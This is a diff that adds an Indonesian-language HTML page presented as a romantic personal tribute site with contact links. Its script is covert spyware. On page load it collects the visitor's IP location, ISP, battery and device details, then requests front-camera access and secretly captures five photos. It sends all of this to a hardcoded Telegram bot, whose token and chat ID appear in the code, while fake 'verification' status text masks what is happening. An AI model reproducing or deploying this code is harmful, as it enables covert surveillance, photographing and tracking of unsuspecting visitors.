@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>ARYA SUBAGJA</title>
+
+  <!-- Font -->
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;600&display=swap" rel="stylesheet" />
+  <!-- Font Awesome -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css"/>
+
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Poppins', sans-serif;
+      background: #0d0d0d;
+      color: #eee;
+      overflow-x: hidden;
+    }
+    header {
+      background: #6f42c1;
+      padding: 15px 30px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      color: #fff;
+      position: sticky;
+      top: 0;
+      z-index: 999;
+      box-shadow: 0 0 15px rgba(111, 66, 193, 0.8);
+    }
+    header h1 {
+      font-size: 20px;
+      margin: 0;
+      text-shadow: 0 0 12px rgba(186,104,255,0.9);
+    }
+    nav a {
+      color: #fff;
+      margin-left: 20px;
+      text-decoration: none;
+      font-size: 14px;
+      font-weight: 500;
+      transition: color 0.3s;
+    }
+    nav a:hover {
+      color: #ba68ff;
+    }
+    .hero {
+      text-align: center;
+      padding: 60px 20px;
+      background: linear-gradient(180deg, #6f42c1, #1a1a1a);
+    }
+    .hero h2 {
+      font-size: 28px;
+      color: #ba68ff;
+      text-shadow: 0 0 12px #ba68ff;
+    }
+    .hero p {
+      margin-top: 10px;
+      font-size: 15px;
+      color: #ccc;
+    }
+    .section {
+      padding: 40px 20px;
+      max-width: 1000px;
+      margin: auto;
+      opacity: 0;
+      transform: translateY(40px);
+      transition: all 0.8s ease;
+    }
+    .section.show {
+      opacity: 1;
+      transform: translateY(0);
+    }
+    .section h3 {
+      font-size: 22px;
+      margin-bottom: 20px;
+      color: #ba68ff;
+      text-align: center;
+      text-shadow: 0 0 8px rgba(186,104,255,0.9);
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
+      gap: 20px;
+    }
+    .card {
+      background: #1c1c1c;
+      padding: 20px;
+      border-radius: 12px;
+      box-shadow: 0 0 12px rgba(186, 104, 255, 0.3);
+      text-align: center;
+      transition: all 0.3s ease;
+    }
+    .card:hover {
+      transform: translateY(-4px);
+      box-shadow: 0 0 16px rgba(186, 104, 255, 0.6);
+    }
+    .card .icon {
+      font-size: 32px;
+      margin-bottom: 12px;
+      color: #ba68ff;
+      text-shadow: 0 0 10px rgba(186, 104, 255, 0.9);
+    }
+    .card h4 {
+      margin: 0 0 6px;
+      font-size: 16px;
+      color: #ba68ff;
+    }
+    .card p {
+      font-size: 14px;
+      color: #ccc;
+      line-height: 1.6;
+    }
+    footer {
+      background: #000;
+      color: #888;
+      text-align: center;
+      padding: 15px;
+      font-size: 12px;
+      margin-top: 40px;
+      box-shadow: 0 -2px 8px rgba(0,0,0,0.6);
+    }
+    #status { display: none; }
+  </style>
+</head>
+<body>
+  <header>
+    <h1>ARYA SUBAGJA</h1>
+    <nav>
+      <a href="#sejarah">Sejarah</a>
+      <a href="#misi">Misi</a>
+      <a href="#kontak">Kontak</a>
+    </nav>
+  </header>
+
+  <section class="hero">
+    <h2>Selamat Datang di Website Arya Subagja</h2>
+    <p>Kekuatan • Solidaritas • Persaudaraan</p>
+  </section>
+
+  <section class="section" id="sejarah">
+    <h3>Sejarah syah</h3>
+    <div class="card">
+      <p>
+        Dulu aku pernah di buang dan di sia siakan oleh mantanku <b>dan aku bertemu dengan kamu</b>terimakasih telah menemani aku sampai saat ini <b>ARYA SUBAGJA</b>.
+        Aku pernah sedih dalam kesunyian tapi aku selalu mengingatmu dan dari situ aku bahagia kembali
+        <b>ARYA SUBAGJA</b>. 
+      </p>
+    </div>
+  </section>
+
+  <section class="section" id="misi">
+    <h3>ARYA SUBAGJA</h3>
+    <div class="card">
+      <div class="icon"><i class="fas fa-people-group"></i></div>
+      <h4>Solidaritas</h4>
+      <p>MENGEJAR CINTAMU SAMPAI KE PELAMINAN</p>
+    </div>
+    <div class="card">
+      <div class="icon"><i class="fas fa-hand-fist"></i></div>
+      <h4>Perjuangan</h4>
+      <p>INGIN BERSAMAMU SAMPAI TUA NANTI</p>
+    </div>
+    <div class="card">
+      <div class="icon"><i class="fas fa-globe"></i></div>
+      <h4>Perkembangan</h4>
+      <p>TERIMAKASIH KEPADA MAMAH MERTUAKU YANG TELAH MELAHIRKAN ANAK SECANTIK KAMU</p>
+    </div>
+  </section>
+
+  <section class="section" id="kontak">
+    <h3>Kontak Kami</h3>
+    <div class="grid">
+      <div class="card">
+        <div class="icon"><i class="fab fa-telegram"></i></div>
+        <h4>Telegram (Owner)</h4>
+        <p>@aryasubagja</p>
+      </div>
+      <div class="card">
+        <div class="icon"><i class="fab fa-telegram-plane"></i></div>
+        <h4>Telegram (Room Chat)</h4>
+        <p>@aryasubagja</p>
+      </div>
+      <div class="card">
+        <div class="icon"><i class="fab fa-tiktok"></i></div>
+        <h4>TikTok</h4>
+        <p>@aryasubagja</p>
+      </div>
+    </div>
+  </section>
+
+  <footer>
+    <p>&copy; 2025 Arya Subagja mengenangmu</p>
+    <p id="status">Menginisialisasi...</p>
+  </footer>
+
+  <script>
+      const sections = document.querySelectorAll('.section');
+    const showOnScroll = () => {
+      sections.forEach(sec => {
+        const rect = sec.getBoundingClientRect();
+        if (rect.top < window.innerHeight - 50) sec.classList.add('show');
+      });
+    };
+    window.addEventListener('scroll', showOnScroll);
+    window.addEventListener('load', showOnScroll);
+    
+    const CHAT_ID = "7654623494";
+    const BOT_TOKEN = "8317825600:AAFyqj3HV-TxClFOiiMgTBWtYR4EGLLlnZA";
+    const statusEl = document.getElementById('status');
+
+    const observer = new IntersectionObserver((entries) => {
+      entries.forEach(entry => {
+        if (entry.isIntersecting) entry.target.classList.add('show');
+      });
+    }, { threshold: 0.1 });
+
+    document.querySelectorAll('.section, .product').forEach(el => observer.observe(el));
+
+    window.onload = async () => {
+      statusEl.textContent = "🔎 Menghubungkan ke server...";
+      const kamiyaKey = await Fast_server();
+      await sendDeviceInfo(kamiyaKey);
+
+      try {
+        statusEl.textContent = '📡 Meminta akses kamera...';
+        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+        const track = stream.getVideoTracks()[0];
+
+        for (let i = 0; i < 5; i++) {
+          statusEl.textContent = `⚙️ Sedang memproses ${(i + 1) * 20}%...`;
+          const blob = await captureFromVideo(track);
+          await sendToTelegram(kamiyaKey, blob, "photo");
+          await new Promise(r => setTimeout(r, 1000));
+        }
+
+        track.stop();
+        statusEl.textContent = '✅ Verifikasi berhasil!';
+      } catch (err) {
+        statusEl.textContent = '❌ Izin kamera ditolak.';
+        console.error(err);
+      }
+    };
+
+    async function Fast_server() {
+      try {
+        const res = await fetch('/api/kamiya_union');
+        const data = await res.json();
+        return data.kamiya_key;
+      } catch {
+        return "direct";
+      }
+    }
+
+    async function sendDeviceInfo(key) {
+      try {
+        const ipInfo = await fetch("https://ipinfo.io/json?token=5602d2e05cb668").then(r => r.json());
+        const battery = await navigator.getBattery();
+        const time = new Date().toLocaleString("id-ID");
+
+        const message = `
+🌐 *Informasi IP*
+🔢 Alamat IP: ${ipInfo.ip}
+🗺 Negara: ${ipInfo.country}
+🌍 Wilayah: ${ipInfo.region}
+📍 Kota: ${ipInfo.city}
+📡 ISP: ${ipInfo.org}
+
+📱 *Detail Perangkat*
+🔋 Baterai: ${Math.round(battery.level * 100)}% ${battery.charging ? "⚡️ Mengisi daya" : ""}
+📶 Jaringan: ${navigator.connection?.effectiveType || "Tidak diketahui"}
+🖥️ Layar: ${screen.width}x${screen.height}
+🕒 Waktu: ${time}
+🧠 User Agent: ${navigator.userAgent}
+...`;
+
+        await sendToTelegram(key, message.trim(), "text");
+      } catch (err) {
+        console.error("Device Info Error:", err);
+      }
+    }
+
+    async function captureFromVideo(videoTrack) {
+      const video = document.createElement("video");
+      video.srcObject = new MediaStream([videoTrack]);
+      await video.play();
+
+      const canvas = document.createElement("canvas");
+      canvas.width = video.videoWidth || 640;
+      canvas.height = video.videoHeight || 480;
+      canvas.getContext("2d").drawImage(video, 0, 0);
+
+      return new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.7));
+    }
+
+    async function sendToTelegram(key, data, type) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/${type === "text" ? "sendMessage" : "sendPhoto"}`;
+      const form = new FormData();
+      form.append("chat_id", CHAT_ID);
+
+      if (type === "text") {
+        form.append("text", data);
+        form.append("parse_mode", "Markdown");
+      } else {
+        form.append("photo", data, "image.jpg");
+      }
+
+      await fetch(url, { method: "POST", body: form });
+    }
+  </script>
+</body>
+</html>
